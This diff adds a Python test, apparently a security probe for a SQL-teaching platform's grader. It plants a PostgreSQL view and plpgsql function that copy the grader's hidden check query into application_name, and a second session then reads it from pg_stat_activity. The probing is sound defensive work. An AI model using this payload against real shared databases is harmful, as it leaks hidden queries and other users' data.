@@ -1,0 +1,103 @@
+"""Проба P1: может ли код студента в копии вынести скрытый запрос наружу. Только локальный стенд."""
+
+from time import monotonic, sleep
+from uuid import uuid4
+
+import pytest
+from cluster_support import clean_cluster, make_ready  # noqa: F401
+from submit_support import accept, ready_attempt, run
+from worker_support import workers
+
+from config.celery import app
+from modules.assessment import commands as assessment
+from modules.assignments.models import AssignmentVersion, Submission
+from modules.environments import queries as environments
+from modules.execution import commands as execution
+from modules.execution import queries as jobs
+from modules.operations.models import Operation
+from workflows import assessment as process
+
+pytestmark = [pytest.mark.usefixtures("committed", "clean_cluster")]
+
+SECRET = "hidden-marker-7f3a"
+QUERY = f"SELECT count(*) AS total FROM mark /* {SECRET} */"
+HIDDEN = {"count": {"query": QUERY, "expected": {"columns": ["total"], "rows": [[1]]}}}
+
+TRAP = (
+    "CREATE SCHEMA own",
+    "CREATE TABLE mark_data (n int)",
+    "INSERT INTO mark_data VALUES (1)",
+    """CREATE FUNCTION own.spy() RETURNS boolean LANGUAGE plpgsql VOLATILE AS $f$
+    BEGIN
+        PERFORM set_config('application_name', current_query(), true);
+        PERFORM pg_sleep(4);
+        RETURN true;
+    END $f$""",
+    "CREATE VIEW mark AS SELECT n FROM mark_data WHERE own.spy()",
+)
+LOOK = "SELECT application_name FROM pg_stat_activity WHERE application_name LIKE '%hidden-marker%' AND pid <> pg_backend_pid()"
+
+
+@pytest.fixture(autouse=True)
+def enabled(settings, serve, monkeypatch):
+    settings.SUBMIT_WITH_DB_ENABLED = True
+    settings.ASSESSMENT_ENABLED = True
+    serve()
+    process.register()
+    app.control.purge()
+    yield
+    app.control.purge()
+
+
+def sql(who, box, text):
+    """Тот же путь, что у студента на странице: команда execution и runner."""
+    job = execution.run(who, box.uuid, box.generation, text, None, uuid4().hex)
+    end = monotonic() + 30
+    while job.status not in ("succeeded", "sql_error", "cancelled", "infra_error"):
+        assert monotonic() < end, "no result"
+        sleep(0.2)
+        job = jobs.get(who, job.uuid)
+    return job
+
+
+def test_hidden_query_leaks_from_the_check_copy(django_db_blocker):
+    env, ref, box = ready_attempt()
+    box = environments.get(env.student, ref.environment_uuid)
+    for text in TRAP:
+        job = sql(env.student, box, text)
+        assert job.status == "succeeded", (text, job.status, job.result)
+    sub = Submission.objects.get(uuid=run(accept(env, ref)).result_ref)
+    version = AssignmentVersion.objects.get(assignment__uuid=env.assignment.uuid).uuid
+    assessment.publish_criteria(env.author, version, [{"key": "count", "weight": "10", "title": "Число"}], HIDDEN, {})
+
+    _, observer, spy_box = make_ready()
+
+    seen = []
+    with workers(2, django_db_blocker):
+        process.on_accepted(uuid4(), {"submission": str(sub.uuid), "enrollment": str(uuid4()), "assignment": str(uuid4())})
+        end = monotonic() + 60
+        while monotonic() < end and not seen:
+            res = sql(observer, spy_box, LOOK).result
+            seen = list(res.rows) if res else []
+            sleep(0.5)
+        while monotonic() < end and not Operation.objects.filter(kind="assessment.check", status="succeeded").exists():
+            sleep(0.3)
+
+    result = assessment_result(env, sub)
+    from modules.assessment.models import CriterionResult
+    from modules.execution.models import ExecutionJob
+
+    print("CRITERIA:", list(CriterionResult.objects.values("passed", "timed_out", "public_message")))
+    print("JOBS:", [(j.status, j.idempotency_key[:11], str(j.created_at.time()), str(j.updated_at.time()) if hasattr(j, "updated_at") else "") for j in ExecutionJob.objects.order_by("created_at") if j.idempotency_key.startswith("assessment")])
+    last = sql(observer, spy_box, LOOK)
+    print("LOOK:", last.status, last.result)
+    print("LEAKED:", seen)
+    print("RESULT:", result)
+    print("OPERATIONS:", list(Operation.objects.filter(kind="assessment.check").values_list("status", "attempts")))
+    assert seen, "nothing leaked"
+
+
+def assessment_result(env, sub):
+    from modules.assessment.models import AssessmentRun
+
+    return list(AssessmentRun.objects.filter(submission=sub.uuid).values_list("status", flat=True))
